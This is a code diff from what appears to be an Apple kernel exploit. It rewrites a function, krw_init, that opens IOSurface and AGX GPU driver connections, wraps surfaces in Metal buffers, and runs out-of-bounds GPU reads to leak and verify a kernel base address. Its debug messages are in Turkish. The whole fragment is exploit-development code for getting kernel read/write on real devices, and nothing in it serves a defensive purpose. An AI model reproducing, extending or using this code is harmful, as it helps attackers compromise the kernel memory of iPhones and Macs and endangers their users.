@@ -521,13 +521,6 @@ int krw_init(void) {
     };
     int activeVariantMode = 0;
 
-    uint32_t chosenSid = 0;
-    IOSurfaceRef chosenSurf = NULL;
-    id<MTLBuffer> chosenBuf = nil;
-    io_connect_t chosenAc = 0;
-    uint64_t chosenGa = 0;
-    uint64_t chosenSpan = 0;
-    size_t chosenAlloc = 0;
     uint64_t foundKva = 0;
     int fallbackErr = KRW_ERR_F1_SURFACE;
 
@@ -579,62 +572,44 @@ int krw_init(void) {
             foundKva = cand;
         }
 
-        if (!chosenSid) {
-            chosenSid = sid;
-            chosenSurf = s;
-            chosenBuf = [gDev newBufferWithBytesNoCopy:base
-                                                length:alloc
-                                               options:MTLResourceStorageModeShared
-                                           deallocator:nil];
-            chosenAc = ac;
-            chosenGa = ga;
-            chosenSpan = span;
-            chosenAlloc = alloc;
-        } else {
-            if (ac) IOServiceClose(ac);
-            CFRelease(s);
+        id<MTLBuffer> tmpBuf = nil;
+        if (ga != 0) {
+            tmpBuf = [gDev newBufferWithBytesNoCopy:base
+                                             length:alloc
+                                            options:MTLResourceStorageModeShared
+                                        deallocator:nil];
         }
-    }
 
-    if (!chosenSid || !chosenSurf) {
-        observer_log(@"F1OOB varyant yüzey oluşturulamadı.");
-        return fallbackErr;
-    }
-
-    if (gSurf) CFRelease(gSurf);
-    if (gAgxConn) IOServiceClose(gAgxConn);
-    gSurf = chosenSurf;
-    gF1Sid = chosenSid;
-    gF1Buf = chosenBuf;
-    gAgxConn = chosenAc;
-    gRawGpuVa = chosenGa;
-    gAgxSpan = chosenSpan;
-
-    void *base = IOSurfaceGetBaseAddress(gSurf);
-    if (chosenGa != 0 && gF1Buf && chosenAlloc >= sizeof(uint64_t)) {
-        uint64_t pattern = 0x4142434445464748ULL;
-        if (base) {
+        if (ga != 0 && tmpBuf && alloc >= sizeof(uint64_t)) {
+            uint64_t pattern = 0x4142434445464748ULL;
             memcpy(base, &pattern, sizeof(pattern));
-        }
-        bool rdOk = false;
-        uint64_t gpuVal0 = raw_gpu_read64_on_buf(gF1Buf, 0, &rdOk);
-        uint64_t cpuVal0 = 0;
-        if (base) {
+            bool rdOk = false;
+            uint64_t gpuVal0 = raw_gpu_read64_on_buf(tmpBuf, 0, &rdOk);
+            uint64_t cpuVal0 = 0;
             memcpy(&cpuVal0, base, sizeof(cpuVal0));
-        }
-        observer_log(@"F1OOB rd64(delta=0) desen testi: ok=%d gpuVal=0x%llx cpuVal=0x%llx",
-                     rdOk ? 1 : 0, gpuVal0, cpuVal0);
+            observer_log(@"[F1OOB:sid=%u] rd64(delta=0) desen testi: ok=%d gpuVal=0x%llx cpuVal=0x%llx",
+                         sid, rdOk ? 1 : 0, gpuVal0, cpuVal0);
 
-        uint64_t scannedKva = scan_window_deltas(gF1Buf, base, chosenAlloc);
-        if (foundKva == 0 && scannedKva != 0) {
-            foundKva = scannedKva;
+            uint64_t scannedKva = scan_window_deltas(tmpBuf, base, alloc);
+            if (foundKva == 0 && scannedKva != 0) {
+                foundKva = scannedKva;
+            }
         }
-    }
 
-    if (verify_kernel_va_range(foundKva)) {
-        gKernelBase = foundKva;
-        gAgxVa = foundKva;
-        return KRW_SUCCESS;
+        if (gSurf) CFRelease(gSurf);
+        if (gAgxConn) IOServiceClose(gAgxConn);
+        gSurf = s;
+        gF1Sid = sid;
+        gF1Buf = tmpBuf;
+        gAgxConn = ac;
+        gRawGpuVa = ga;
+        gAgxSpan = span;
+
+        if (verify_kernel_va_range(foundKva)) {
+            gKernelBase = foundKva;
+            gAgxVa = foundKva;
+            return KRW_SUCCESS;
+        }
     }
 
     return KRW_ERR_NO_KVA_LEAK;
